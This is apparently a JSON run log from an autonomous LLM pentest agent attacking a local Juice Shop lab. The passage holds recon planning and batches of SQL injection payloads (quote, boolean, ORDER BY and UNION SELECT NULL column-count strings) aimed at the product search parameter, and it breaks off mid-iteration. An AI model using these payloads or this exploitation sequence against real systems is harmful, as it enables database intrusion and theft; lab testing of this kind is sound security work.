@@ -1,0 +1,3280 @@
+{
+  "workflow_result": null,
+  "page_posture": null,
+  "execution_scope": "cold_start",
+  "mode": "autonomous",
+  "run_id": "RUN-DASH-f5c26bf98399419a8b2e0ad38eda5642",
+  "target_id": "lab-juice-shop",
+  "target_origin": "http://127.0.0.1:18089",
+  "requested_planner_mode": "LLM",
+  "actual_planner_mode": "LLM",
+  "control_mode": "AUTONOMOUS",
+  "provider": "openai-compatible",
+  "model": "cmc/deepseek/deepseek-v4.1-flash",
+  "data_origin": "REAL_LAB",
+  "simulated": false,
+  "started_at_utc": "2026-12-29T04:19:56.888371Z",
+  "ended_at_utc": "2026-12-29T04:23:30.939123Z",
+  "decisions_count": 5,
+  "approved_actions_count": 5,
+  "denied_actions_count": 0,
+  "network_dispatch_count": 38,
+  "unsafe_dispatch_count": 0,
+  "observations_added_count": 23,
+  "pause_count": 0,
+  "operator_approvals_count": 0,
+  "operator_rejections_count": 0,
+  "plan_versions_count": 5,
+  "ac02_orphan_subgoals": [],
+  "kept_plan_counts": {
+    "KEPT_VALID": 0,
+    "KEPT_STALE": 0,
+    "KEPT_UNKNOWN": 0
+  },
+  "hypothesis_evidence_count": 0,
+  "stop_reason": "MAX_DECISIONS_REACHED",
+  "traces": [
+    {
+      "iteration": 1,
+      "decision_id": "DEC-9001276f",
+      "timestamp_utc": "2026-12-29T04:20:28.681455Z",
+      "state_fingerprint": "38abc61f83b2860b",
+      "planner_requested_mode": "LLM",
+      "planner_actual_mode": "LLM",
+      "proposal": {
+        "schema_version": "1.0",
+        "plan_id": "PLAN-AUTONOMOUS-001-01",
+        "objective_id": "OBJ-AUTONOMOUS-001",
+        "action_id": "ACTION-RECON-002",
+        "target_id": "lab-juice-shop",
+        "reason_code": "No hypotheses, no previous_attempts and empty endpoint_contracts/app_model mean no probe input can be validated yet; the unknowns list names 8 unclassified endpoints (/api/BasketItems, /api/Challenges, /api/Feedbacks, /api/Products, /api/Quantitys, /api/Users, /redirect, /rest/basket/1) while 10 parameters are only partially attributed to surfaces. Services=['HTTP'] satisfies the target_visible+service_observed preconditions of ACTION-RECON-002. Expected observation: enumerated ENDPOINT/PARAMETER facts binding the listed parameters (q, comment, rating, email, password, securityQuestion, securityAnswer, to) to concrete endpoints plus their observed field types/constraints. Falsifier: if recon returns no parameter-level facts for the unknown endpoints, fall back to zero-noise ACTION-SCAN-001 for CANDIDATE_FINDING coverage before any payload probe. Recon precedes web tests because INPUT_REJECTED/CONTRACT_REJECTED outcomes then do not consume probe budget.",
+        "confidence": 0.82,
+        "tool_assessment": [
+          {
+            "action_id": "ACTION-RECON-002",
+            "applicable": true,
+            "reason_code": "SELECTED_NEXT_ACTION",
+            "rationale": "Preconditions met (service HTTP observed). Cheapest way to convert 8 unknown endpoints and unattributed parameters into endpoint_contracts; noise 2.0, cost 1."
+          },
+          {
+            "action_id": "ACTION-RECON-001",
+            "applicable": false,
+            "reason_code": "PRECONDITION_ALREADY_SATISFIED",
+            "rationale": "Service already observed (HTTP) and target visible; would only re-confirm TARGET/SERVICE at extra noise with no new classification value."
+          },
+          {
+            "action_id": "ACTION-END-001",
+            "applicable": false,
+            "reason_code": "OBJECTIVE_NOT_SATISFIED",
+            "rationale": "Objective unmet: no confirmed finding and no candidate finding recorded yet; stopping now yields no evidence."
+          },
+          {
+            "action_id": "ACTION-END-002",
+            "applicable": false,
+            "reason_code": "OBJECTIVE_NOT_SATISFIED",
+            "rationale": "No SIGNAL or TESTED_NEGATIVE outcome exists to justify an evidence-based stop."
+          },
+          {
+            "action_id": "ACTION-END-003",
+            "applicable": false,
+            "reason_code": "OBJECTIVE_NOT_SATISFIED",
+            "rationale": "Surface remains unclassified per unknowns list; premature termination would leave the /api/* endpoints unevaluated."
+          },
+          {
+            "action_id": "ACTION-WEB-002",
+            "applicable": false,
+            "reason_code": "DEFERRED_PENDING_RECON",
+            "rationale": "XSS marker probe (inert_tag_marker/escaped_tag_marker) needs a chosen parameter; /api/Feedbacks|comment is a candidate but its contract is not yet observed."
+          },
+          {
+            "action_id": "ACTION-WEB-003",
+            "applicable": false,
+            "reason_code": "DEFERRED_PENDING_RECON",
+            "rationale": "traversal_probe is aimed at /redirect|to, which is still unclassified and has no observed endpoint_contract."
+          },
+          {
+            "action_id": "ACTION-SCAN-001",
+            "applicable": true,
+            "reason_code": "SCHEDULED_LOW_NOISE_COVERAGE",
+            "rationale": "Zero noise_cost, cost 1, preconditions met; scheduled as step 2 to yield CANDIDATE_FINDING ranking after recon fixes the endpoint list."
+          },
+          {
+            "action_id": "ACTION-PROBE-001",
+            "applicable": false,
+            "reason_code": "DEFERRED_PENDING_RECON",
+            "rationale": "Payload+variants batch requires an observed parameter with known constraints to avoid INPUT_REJECTED/CONTRACT_REJECTED; endpoint_contracts is empty today."
+          },
+          {
+            "action_id": "ACTION-WEB-001",
+            "applicable": false,
+            "reason_code": "DEFERRED_PENDING_RECON",
+            "rationale": "baseline/quote/balance SQLi shapes target /rest/products/search|q, but the q contract (type/constraints) is unobserved; would risk contract rejection now."
+          }
+        ],
+        "subgoals": [
+          {
+            "subgoal_id": "SG-01",
+            "statement": "Resolve the unclassified /api/* surface into concrete endpoint+parameter pairs with observed field types and constraints, so later probes submit contract-valid payloads.",
+            "success_predicate": "endpoint_contracts non-empty for at least /rest/products/search|q and /api/Feedbacks|comment or /redirect|to, with example values observed."
+          },
+          {
+            "subgoal_id": "SG-02",
+            "statement": "Obtain zero-noise candidate findings across the observed HTTP surface to rank which endpoint/parameter pairs are worth a payload probe.",
+            "success_predicate": "At least one CANDIDATE_FINDING recorded against a named endpoint/parameter."
+          }
+        ],
+        "steps": [
+          {
+            "step": 1,
+            "action_id": "ACTION-RECON-002",
+            "linked_subgoal_id": "SG-01"
+          },
+          {
+            "step": 2,
+            "action_id": "ACTION-SCAN-001",
+            "linked_subgoal_id": "SG-02"
+          }
+        ],
+        "arguments": {
+          "view": "PAGE_POSTURE"
+        }
+      },
+      "safety_decision": "APPROVED",
+      "safety_reason": "SAFETY_GATE_PASSED",
+      "dispatched": true,
+      "intent_evidence_id": null,
+      "result_evidence_id": "EV-ACTION_RECON_002_SUMMARY-395dbd0a5ecf",
+      "observation_ids": [
+        "OBS-DISC-656b0dfb99844279a72a049236c4ec22"
+      ],
+      "new_facts_count": 1,
+      "outcome": "SUCCESS",
+      "step_id": "STEP-f5c26bf9-001",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "tool_call_ids": [
+        "CALL-a11862f318ef"
+      ],
+      "evidence_ids": [
+        "EV-ACTION_RECON_002_SUMMARY-395dbd0a5ecf"
+      ],
+      "finding_ids": [],
+      "started_at_utc": "2026-12-29T04:20:28.642807Z",
+      "ended_at_utc": "2026-12-29T04:20:28.681455Z",
+      "duration_ms": 42,
+      "decision_origin": "llm_harness",
+      "provider_kind": "HARNESS",
+      "provider_response_id": null,
+      "prompt_sha256": null,
+      "response_sha256": null,
+      "model": "cmc/deepseek/deepseek-v4.1-flash",
+      "provider_latency_ms": 27202.4,
+      "tokens": null,
+      "tool_assessment": [
+        {
+          "action_id": "ACTION-RECON-002",
+          "applicable": true,
+          "reason_code": "SELECTED_NEXT_ACTION",
+          "rationale": "Preconditions met (service HTTP observed). Cheapest way to convert 8 unknown endpoints and unattributed parameters into endpoint_contracts; noise 2.0, cost 1."
+        },
+        {
+          "action_id": "ACTION-RECON-001",
+          "applicable": false,
+          "reason_code": "PRECONDITION_ALREADY_SATISFIED",
+          "rationale": "Service already observed (HTTP) and target visible; would only re-confirm TARGET/SERVICE at extra noise with no new classification value."
+        },
+        {
+          "action_id": "ACTION-END-001",
+          "applicable": false,
+          "reason_code": "OBJECTIVE_NOT_SATISFIED",
+          "rationale": "Objective unmet: no confirmed finding and no candidate finding recorded yet; stopping now yields no evidence."
+        },
+        {
+          "action_id": "ACTION-END-002",
+          "applicable": false,
+          "reason_code": "OBJECTIVE_NOT_SATISFIED",
+          "rationale": "No SIGNAL or TESTED_NEGATIVE outcome exists to justify an evidence-based stop."
+        },
+        {
+          "action_id": "ACTION-END-003",
+          "applicable": false,
+          "reason_code": "OBJECTIVE_NOT_SATISFIED",
+          "rationale": "Surface remains unclassified per unknowns list; premature termination would leave the /api/* endpoints unevaluated."
+        },
+        {
+          "action_id": "ACTION-WEB-002",
+          "applicable": false,
+          "reason_code": "DEFERRED_PENDING_RECON",
+          "rationale": "XSS marker probe (inert_tag_marker/escaped_tag_marker) needs a chosen parameter; /api/Feedbacks|comment is a candidate but its contract is not yet observed."
+        },
+        {
+          "action_id": "ACTION-WEB-003",
+          "applicable": false,
+          "reason_code": "DEFERRED_PENDING_RECON",
+          "rationale": "traversal_probe is aimed at /redirect|to, which is still unclassified and has no observed endpoint_contract."
+        },
+        {
+          "action_id": "ACTION-SCAN-001",
+          "applicable": true,
+          "reason_code": "SCHEDULED_LOW_NOISE_COVERAGE",
+          "rationale": "Zero noise_cost, cost 1, preconditions met; scheduled as step 2 to yield CANDIDATE_FINDING ranking after recon fixes the endpoint list."
+        },
+        {
+          "action_id": "ACTION-PROBE-001",
+          "applicable": false,
+          "reason_code": "DEFERRED_PENDING_RECON",
+          "rationale": "Payload+variants batch requires an observed parameter with known constraints to avoid INPUT_REJECTED/CONTRACT_REJECTED; endpoint_contracts is empty today."
+        },
+        {
+          "action_id": "ACTION-WEB-001",
+          "applicable": false,
+          "reason_code": "DEFERRED_PENDING_RECON",
+          "rationale": "baseline/quote/balance SQLi shapes target /rest/products/search|q, but the q contract (type/constraints) is unobserved; would risk contract rejection now."
+        }
+      ],
+      "plan_version": 1
+    },
+    {
+      "iteration": 2,
+      "decision_id": "DEC-4f85ac91",
+      "timestamp_utc": "2026-12-29T04:20:53.791578Z",
+      "state_fingerprint": "10dc8e6174498785",
+      "planner_requested_mode": "LLM",
+      "planner_actual_mode": "LLM",
+      "proposal": {
+        "schema_version": "1.0",
+        "plan_id": "PLAN-001",
+        "objective_id": "OBJ-AUTONOMOUS-001",
+        "action_id": "ACTION-PROBE-001",
+        "target_id": "lab-juice-shop",
+        "reason_code": "hypotheses list is empty, so no hypothesis_id to cite. State: service_observed (HTTP at /), zero previous_attempts, endpoints+parameters observed but unclassified. Chosen surface: GET /rest/products/search|q \u2014 a search parameter whose value is reflected into a database query. Expected observation: baseline \"apple'\" returns a server error/500 or empty result set distinct from the plain query control, while \"apple' AND 1=1--\" matches the plain-query result count and \"apple' AND 1=2--\" returns fewer/no rows; ORDER BY 1 vs ORDER BY 10 diverging (error or count change) plus a NULL-column UNION returning a different row count/200 would indicate a column count. Falsifier: all variants return byte-identical bodies/status to each control with no error text, no boolean divergence and no UNION row-count change, which would be TESTED_NEGATIVE for SQLI on q. Batch used (9 variants) instead of one plan per shape.",
+        "confidence": 0.6,
+        "resource_ref": "/rest/products/search",
+        "parameter_name": "q",
+        "tool_assessment": [
+          {
+            "action_id": "ACTION-PROBE-001",
+            "applicable": true,
+            "reason_code": "SELECTED",
+            "rationale": "Selected: only action whose schema accepts an explicit payload batch; GET /rest/products/search|q is the highest-value observed unclassified parameter for SQLI shapes."
+          },
+          {
+            "action_id": "ACTION-SCAN-001",
+            "applicable": true,
+            "reason_code": "DEFERRED_LOW_VALUE",
+            "rationale": "Inert, 0-noise scan is available (target_visible, service_observed) and would help classify the 8 unclassified surface endpoints; deferred behind the higher-value probe."
+          },
+          {
+            "action_id": "ACTION-RECON-002",
+            "applicable": true,
+            "reason_code": "DEFERRED_LOW_VALUE",
+            "rationale": "Preconditions met; would enumerate further ENDPOINT/PARAMETER facts for the unclassified surface listed in unknowns."
+          },
+          {
+            "action_id": "ACTION-RECON-001",
+            "applicable": false,
+            "reason_code": "ALREADY_OBSERVED",
+            "rationale": "Target and HTTP service already observed (services non-empty), so no new TARGET/SERVICE fact is expected from a bare target recon."
+          },
+          {
+            "action_id": "ACTION-WEB-001",
+            "applicable": true,
+            "reason_code": "OVERLAPS_SELECTED",
+            "rationale": "baseline/quote/balance families cover the same ground as the SQLI batch and are not the chosen next step; redundant with ACTION-PROBE-001 here."
+          },
+          {
+            "action_id": "ACTION-WEB-002",
+            "applicable": true,
+            "reason_code": "CANDIDATE_LATER",
+            "rationale": "inert_tag_marker/escaped_tag_marker fits /api/Feedbacks|comment (stored XSS surface); a valid candidate after the SQLI batch."
+          },
+          {
+            "action_id": "ACTION-WEB-003",
+            "applicable": true,
+            "reason_code": "CANDIDATE_LATER",
+            "rationale": "traversal_probe fits /redirect|to and the apply/ path endpoints; a valid candidate after the SQLI batch."
+          },
+          {
+            "action_id": "ACTION-END-001",
+            "applicable": false,
+            "reason_code": "WORK_REMAINS",
+            "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+          },
+          {
+            "action_id": "ACTION-END-002",
+            "applicable": false,
+            "reason_code": "WORK_REMAINS",
+            "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+          },
+          {
+            "action_id": "ACTION-END-003",
+            "applicable": false,
+            "reason_code": "WORK_REMAINS",
+            "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+          }
+        ],
+        "subgoals": [
+          {
+            "subgoal_id": "SG-001",
+            "statement": "Determine whether /rest/products/search parameter q is injectable (SQLI) using a quote/boolean/ORDER BY/UNION batch, distinguishing injected behaviour from the plain-query control.",
+            "success_predicate": "A CONFIRMED_FINDING on SQLI in /rest/products/search|q, or TESTED_NEGATIVE with all variants behaviourally identical to their controls."
+          }
+        ],
+        "steps": [
+          {
+            "step": 1,
+            "action_id": "ACTION-PROBE-001",
+            "linked_subgoal_id": "SG-001"
+          }
+        ],
+        "arguments": {
+          "payload": "apple'",
+          "variants": [
+            "apple''",
+            "apple'--",
+            "apple' AND 1=1--",
+            "apple' AND 1=2--",
+            "apple' ORDER BY 1--",
+            "apple' ORDER BY 10--",
+            "apple' UNION SELECT NULL--",
+            "apple' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--"
+          ],
+          "method": "GET",
+          "intent_family": "SQLI"
+        }
+      },
+      "safety_decision": "APPROVED",
+      "safety_reason": "SAFETY_GATE_PASSED",
+      "dispatched": true,
+      "intent_evidence_id": "EV-INTENT-743bad6ceb39",
+      "result_evidence_id": "EV-ACTION_PROBE_001_VERIFICATION-05e8219f0c88",
+      "observation_ids": [
+        "OBS-VERIF-193469dd"
+      ],
+      "new_facts_count": 18,
+      "outcome": "SUCCESS",
+      "step_id": "STEP-f5c26bf9-002",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "tool_call_ids": [
+        "CALL-63c1fcb53e38"
+      ],
+      "evidence_ids": [
+        "EV-INTENT-77c38162c21d",
+        "EV-RESULT-8398121243f3",
+        "EV-INTENT-743bad6ceb39",
+        "EV-RESULT-8b52cfd4d55c",
+        "EV-ACTION_PROBE_001_VERIFICATION-05e8219f0c88",
+        "EV-INTENT-9c4988221dff",
+        "EV-RESULT-f04f770f0cfb",
+        "EV-INTENT-e4dec142db3a",
+        "EV-RESULT-c365a90e0e04",
+        "EV-ACTION_PROBE_001_VERIFICATION-97310855aa03",
+        "EV-INTENT-9c66f98ba35d",
+        "EV-RESULT-a6d64eb1910d",
+        "EV-INTENT-66135b0fa325",
+        "EV-RESULT-645d3c19830a",
+        "EV-ACTION_PROBE_001_VERIFICATION-6872d15f1943",
+        "EV-INTENT-bd62a0b8e21e",
+        "EV-RESULT-e3783e7f96b3",
+        "EV-INTENT-6c2455af5fd6",
+        "EV-RESULT-2a254f4a93ca",
+        "EV-ACTION_PROBE_001_VERIFICATION-61fb4999275c",
+        "EV-INTENT-66cc5a8da717",
+        "EV-RESULT-00ef6d4b95bb",
+        "EV-INTENT-30c7aec99e16",
+        "EV-RESULT-cfe824cdccfa",
+        "EV-ACTION_PROBE_001_VERIFICATION-6ea1c8375dab",
+        "EV-INTENT-8931a94788cc",
+        "EV-RESULT-89870eefb66c",
+        "EV-INTENT-a257533cde7b",
+        "EV-RESULT-d22d8ee9b2f0",
+        "EV-ACTION_PROBE_001_VERIFICATION-5348de494763",
+        "EV-INTENT-5e4e08ff98de",
+        "EV-RESULT-d71cc9905048",
+        "EV-INTENT-bcede7b29836",
+        "EV-RESULT-8128d9ba8411",
+        "EV-ACTION_PROBE_001_VERIFICATION-f376f9d21122",
+        "EV-INTENT-6a8153537940",
+        "EV-RESULT-ec71c39dc379",
+        "EV-INTENT-eb91a0b47b29",
+        "EV-RESULT-57cb9945f0df",
+        "EV-ACTION_PROBE_001_VERIFICATION-84fceef2f5d2",
+        "EV-INTENT-ba220943cc15",
+        "EV-RESULT-58e508ba7cc9",
+        "EV-INTENT-2259c40d503e",
+        "EV-RESULT-5db14235b0e0",
+        "EV-ACTION_PROBE_001_VERIFICATION-c7fab2b99552"
+      ],
+      "finding_ids": [
+        "FIND-PROBE-84c1215d",
+        "FIND-PROBE-346f429f",
+        "FIND-PROBE-4316dfa4",
+        "FIND-PROBE-47121539",
+        "FIND-PROBE-e0e39b99",
+        "FIND-PROBE-908910ff",
+        "FIND-PROBE-09f35732",
+        "FIND-PROBE-bb984217",
+        "FIND-PROBE-e2f0798a"
+      ],
+      "started_at_utc": "2026-12-29T04:20:48.809235Z",
+      "ended_at_utc": "2026-12-29T04:20:53.791578Z",
+      "duration_ms": 4982,
+      "decision_origin": "llm_harness",
+      "provider_kind": "HARNESS",
+      "provider_response_id": null,
+      "prompt_sha256": null,
+      "response_sha256": null,
+      "model": "cmc/deepseek/deepseek-v4.1-flash",
+      "provider_latency_ms": 20064.5,
+      "tokens": null,
+      "tool_assessment": [
+        {
+          "action_id": "ACTION-PROBE-001",
+          "applicable": true,
+          "reason_code": "SELECTED",
+          "rationale": "Selected: only action whose schema accepts an explicit payload batch; GET /rest/products/search|q is the highest-value observed unclassified parameter for SQLI shapes."
+        },
+        {
+          "action_id": "ACTION-SCAN-001",
+          "applicable": true,
+          "reason_code": "DEFERRED_LOW_VALUE",
+          "rationale": "Inert, 0-noise scan is available (target_visible, service_observed) and would help classify the 8 unclassified surface endpoints; deferred behind the higher-value probe."
+        },
+        {
+          "action_id": "ACTION-RECON-002",
+          "applicable": true,
+          "reason_code": "DEFERRED_LOW_VALUE",
+          "rationale": "Preconditions met; would enumerate further ENDPOINT/PARAMETER facts for the unclassified surface listed in unknowns."
+        },
+        {
+          "action_id": "ACTION-RECON-001",
+          "applicable": false,
+          "reason_code": "ALREADY_OBSERVED",
+          "rationale": "Target and HTTP service already observed (services non-empty), so no new TARGET/SERVICE fact is expected from a bare target recon."
+        },
+        {
+          "action_id": "ACTION-WEB-001",
+          "applicable": true,
+          "reason_code": "OVERLAPS_SELECTED",
+          "rationale": "baseline/quote/balance families cover the same ground as the SQLI batch and are not the chosen next step; redundant with ACTION-PROBE-001 here."
+        },
+        {
+          "action_id": "ACTION-WEB-002",
+          "applicable": true,
+          "reason_code": "CANDIDATE_LATER",
+          "rationale": "inert_tag_marker/escaped_tag_marker fits /api/Feedbacks|comment (stored XSS surface); a valid candidate after the SQLI batch."
+        },
+        {
+          "action_id": "ACTION-WEB-003",
+          "applicable": true,
+          "reason_code": "CANDIDATE_LATER",
+          "rationale": "traversal_probe fits /redirect|to and the apply/ path endpoints; a valid candidate after the SQLI batch."
+        },
+        {
+          "action_id": "ACTION-END-001",
+          "applicable": false,
+          "reason_code": "WORK_REMAINS",
+          "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+        },
+        {
+          "action_id": "ACTION-END-002",
+          "applicable": false,
+          "reason_code": "WORK_REMAINS",
+          "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+        },
+        {
+          "action_id": "ACTION-END-003",
+          "applicable": false,
+          "reason_code": "WORK_REMAINS",
+          "rationale": "Objective not satisfied: no probes attempted yet, hypotheses empty, surface still unclassified."
+        }
+      ],
+      "plan_version": 2
+    },
+    {
+      "iteration": 3,
+      "decision_id": "DEC-91806598",
+      "timestamp_utc": "2026-12-29T04:21:55.337297Z",
+      "state_fingerprint": "7bdcc8f8b2f2e3ee",
+      "planner_requested_mode": "LLM",
+      "planner_actual_mode": "LLM",
+      "proposal": {
+        "schema_version": "1.0",
+        "plan_id": "PLAN-JS-SEARCH-UNIONCOLS-001",
+        "objective_id": "OBJ-AUTONOMOUS-001",
+        "action_id": "ACTION-PROBE-001",
+        "target_id": "lab-juice-shop",
+        "reason_code": "Prior ACTION-PROBE-001 on /rest/products/search:q returned SIGNAL (SQLITE_ERROR near \"UNION\": syntax error), so the value reaches the SQL parser. An error at UNION with a quote payload means the LIKE literal and both enclosing parentheses were not closed; the next step is a closed-paren UNION column-count batch (counts 1..10, one action via variants) to find the matching Products result width and confirm exploitable SQLI. No hypothesis_id exists in the observed state to cite.",
+        "confidence": 0.78,
+        "resource_ref": "/rest/products/search",
+        "parameter_name": "q",
+        "tool_assessment": [
+          {
+            "action_id": "ACTION-PROBE-001",
+            "applicable": true,
+            "reason_code": "SELECTED: prior SIGNAL confirms SQLI at q; runs UNION column counts 1..10 in one batch."
+          },
+          {
+            "action_id": "ACTION-WEB-001",
+            "applicable": false,
+            "rationale": "baseline/quote/balance families would re-test quote behavior already evidenced by the SQL parser error."
+          },
+          {
+            "action_id": "ACTION-WEB-002",
+            "applicable": false,
+            "rationale": "XSS marker families are not indicated by a SQL syntax-error signal."
+          },
+          {
+            "action_id": "ACTION-WEB-003",
+            "applicable": false,
+            "rationale": "Traversal probe family does not match the observed SQLI signal on q."
+          },
+          {
+            "action_id": "ACTION-SCAN-001",
+            "applicable": false,
+            "rationale": "Inert scan yields candidates only; we already have a confirmed SQLI signal at q to refine."
+          },
+          {
+            "action_id": "ACTION-RECON-002",
+            "applicable": false,
+            "rationale": "Endpoints and parameters are already enumerated; no new recon facts needed for this step."
+          },
+          {
+            "action_id": "ACTION-RECON-001",
+            "applicable": false,
+            "rationale": "Target and HTTP service are already observed (services=[HTTP]); recon would add nothing."
+          },
+          {
+            "action_id": "ACTION-END-001",
+            "applicable": false,
+            "rationale": "No stop condition triggered; a verified SQLI signal warrants follow-up exploitation."
+          },
+          {
+            "action_id": "ACTION-END-002",
+            "applicable": false,
+            "rationale": "Continue path: confirmed injectable parameter still needs column-width determination."
+          },
+          {
+            "action_id": "ACTION-END-003",
+            "applicable": false,
+            "rationale": "Termination not appropriate while an active SQLI signal is unresolved."
+          }
+        ],
+        "subgoals": [
+          {
+            "subgoal_id": "SG-UNION-COLS",
+            "statement": "Determine the Products result-set column count reachable by UNION on /rest/products/search?q using closed-paren injection shapes for counts 1..10.",
+            "success_predicate": "One column-count payload returns a non-SQL-error product response consistent with UNION output while the other counts return column-count mismatch errors, confirming the injectable query is exploitable."
+          }
+        ],
+        "steps": [
+          {
+            "step": 1,
+            "action_id": "ACTION-PROBE-001",
+            "linked_subgoal_id": "SG-UNION-COLS"
+          }
+        ],
+        "arguments": {
+          "payload": "')) UNION SELECT NULL-- -",
+          "variants": [
+            "')) UNION SELECT NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -",
+            "')) UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -"
+          ],
+          "method": "GET",
+          "intent_family": "SQLI"
+        }
+      },
+      "safety_decision": "APPROVED",
+      "safety_reason": "SAFETY_GATE_PASSED",
+      "dispatched": true,
+      "intent_evidence_id": "EV-INTENT-1dec0c2a5840",
+      "result_evidence_id": "EV-ACTION_PROBE_001_VERIFICATION-77019ae77e71",
+      "observation_ids": [
+        "OBS-VERIF-59388486"
+      ],
+      "new_facts_count": 2,
+      "outcome": "SUCCESS",
+      "step_id": "STEP-f5c26bf9-003",
+      "agent_id": "autonomous-runner",
+      "attempt": 1,
+      "tool_call_ids": [
+        "CALL-dff582f9cdb1"
+      ],
+      "evidence_ids": [
+        "EV-INTENT-9f41e7867418",
+        "EV-RESULT-a6a86b5c915c",
+        "EV-INTENT-1dec0c2a5840",
+        "EV-RESULT-13c8aa575a26",
+        "EV-ACTION_PROBE_001_VERIFICATION-77019ae77e71"
+      ],
+      "finding_ids": [
+        "FIND-PROBE-6deefc82"
+      ],
+      "started_at_utc": "2026-12-29T04:21:54.780170Z",
+      "ended_at_utc": "2026-12-29T04:21:55.337297Z",
+      "duration_ms": 557,
+      "decision_origin": "llm_harness",
+      "provider_kind": "HARNESS",
+      "provider_response_id": null,
+      "prompt_sha256": null,
+      "response_sha256": null,
+      "model": "cmc/deepseek/deepseek-v4.1-flash",
+      "provider_latency_ms": 60855.8,
+      "tokens": null,
+      "tool_assessment": [
+        {
+          "action_id": "ACTION-PROBE-001",
+          "applicable": true,
+          "reason_code": "SELECTED: prior SIGNAL confirms SQLI at q; runs UNION column counts 1..10 in one batch."
+        },
+        {
+          "action_id": "ACTION-WEB-001",
+          "applicable": false,
+          "rationale": "baseline/quote/balance families would re-test quote behavior already evidenced by the SQL parser error."
+        },
+        {
+          "action_id": "ACTION-WEB-002",
+          "applicable": false,
+          "rationale": "XSS marker families are not indicated by a SQL syntax-error signal."
+        },
+        {
+          "action_id": "ACTION-WEB-003",
+          "applicable": false,
+          "rationale": "Traversal probe family does not match the observed SQLI signal on q."
+        },
+        {
+          "action_id": "ACTION-SCAN-001",
+          "applicable": false,
+          "rationale": "Inert scan yields candidates only; we already have a confirmed SQLI signal at q to refine."
+        },
+        {
+          "action_id": "ACTION-RECON-002",
+          "applicable": false,
+          "rationale": "Endpoints and parameters are already enumerated; no new recon facts needed for this step."
+        },
+        {
+          "action_id": "ACTION-RECON-001",
+          "applicable": false,
+          "rationale": "Target and HTTP service are already observed (services=[HTTP]); recon would add nothing."
+        },
+        {
+          "action_id": "ACTION-END-001",
+          "applicable": false,
+          "rationale": "No stop condition triggered; a verified SQLI signal warrants follow-up exploitation."
+        },
+        {
+          "action_id": "ACTION-END-002",
+          "applicable": false,
+          "rationale": "Continue path: confirmed injectable parameter still needs column-width determination."
+        },
+        {
+          "action_id": "ACTION-END-003",
+          "applicable": false,
+          "rationale": "Termination not appropriate while an active SQLI signal is unresolved."
+        }
+      ],
+      "plan_version": 3
+    },
+    {
+      "iteration": 4,
+      "decision_id": "DEC-01c3373c",
+      "timestamp_utc": "2026-12-29T04:22:40.179047Z",
+      "state_fingerprint": "738854b4a13538a9",
+      "planner_requested_mode": "LLM",
+      "planner_actual_mode": "LLM",
+      "proposal": {
+        "schema_version": "1.0",
+        "plan_id": "PLAN-SQLI-COLS-001",
+        "objective_id": "OBJ-AUTONOMOUS-001",
+        "action_id": "ACTION-PROBE-001",
+        "target_id": "lab-juice-shop",
+        "reason_code": "Prior ACTION-PROBE-001 on /rest/products/search:q returned SIGNAL with DB error \"SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns\", so q is an injectable UNION sink in a SQLite backend (service observed: HTTP, endpoint@/). No hypothesis exists in the observation state (hypotheses=[]), so none is cited. EXPECTED OBSERVATION: exactly one NULL count in 1..10 (likely 9 for a Products table projection) returns a 200 product/JSO\u00d1 row set differing from the column-count error while neighbours still error, re-verifying the sink with per-variant controls. FALSIFIER: all counts 1..10 return the same column-count error or uniform generic failure -> UNION-SELECT not viable at q, pivot to boolean/time-based SQLI shapes on the same parameter. Batch is used rather than one plan per column shape.",
+        "confidence": 0.82,
+        "resource_ref": "/rest/products/search|q",
+        "parameter_name": "q",
+        "tool_assessment": [
+          {
+            "action_id": "ACTION-PROBE-001",
+            "applicable": true,
+            "reason_code": "MATCH",
+            "rationale": "Supports one payload plus up to 9 variants under one envelope, so UNION column counts 1..10 can be enumerated with per-variant controls in a single plan instead of ten plans."
+          },
+          {
+            "action_id": "ACTION-WEB-001",
+            "applicable": false,
+            "reason_code": "LOW_YIELD",
+            "rationale": "baseline/quote/balance emits one shape per call with equal noise; SIGNAL already obtained, so batched column-count enumeration is the more discriminating follow-up."
+          },
+          {
+            "action_id": "ACTION-WEB-002",
+            "applicable": false,
+            "reason_code": "FAMILY_MISMATCH",
+            "rationale": "XSS family (inert/escaped tag marker) does not test this q parameter's SQLite UNION error signal."
+          },
+          {
+            "action_id": "ACTION-WEB-003",
+            "applicable": false,
+            "reason_code": "FAMILY_MISMATCH",
+            "rationale": "Path traversal family; no path-shaped signal observed on q, and PATH testing would not resolve the UNION column count."
+          },
+          {
+            "action_id": "ACTION-SCAN-001",
+            "applicable": false,
+            "reason_code": "LOW_YIELD",
+            "rationale": "Inert broad scan cannot issue control-paired SQLI payloads or count UNION columns; adds noise without resolving the confirmed q signal."
+          },
+          {
+            "action_id": "ACTION-RECON-002",
+            "applicable": false,
+            "reason_code": "ALREADY_OBSERVED",
+            "rationale": "Endpoints and parameters are already enumerated in the observation; no new surface classification is needed for this SQLi confirmation step."
+          },
+          {
+            "action_id": "ACTION-RECON-001",
+            "applicable": false,
+            "reason_code": "ALREADY_OBSERVED",
+            "rationale": "Target and service already observed (services=[HTTP, endpoint@/]); rediscovery costs noise without narrowing the q injection point."
+          },
+          {
+            "action_id": "ACTION-END-001",
+            "applicable": false,
+            "reason_code": "PREMISE_UNMET",
+            "rationale": "Stopping now would abandon an active exploitation thread with a verified SIGNAL and no closed subgoal."
+          },
+          {
+            "action_id": "ACTION-END-002",
+            "applicable": false,
